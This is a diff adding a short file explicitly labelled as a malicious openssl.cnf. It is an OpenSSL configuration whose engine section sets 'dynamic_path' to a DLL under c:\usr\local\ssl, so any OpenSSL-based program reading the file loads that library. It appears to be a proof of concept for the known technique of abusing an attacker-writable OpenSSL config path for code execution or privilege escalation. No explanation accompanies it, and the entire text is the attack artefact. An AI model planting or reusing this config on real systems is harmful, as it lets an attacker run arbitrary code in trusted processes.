@@ -1,0 +1,12 @@
+# Malicious openssl.cnf
+openssl_conf = openssl_init
+[openssl_init]
+engines = engine_section
+
+[engine_section]
+cmd = cmd_section
+
+[cmd_section]
+engine_id = cmd
+dynamic_path = c:\\usr\\local\\ssl\\calc.dll
+init = 0
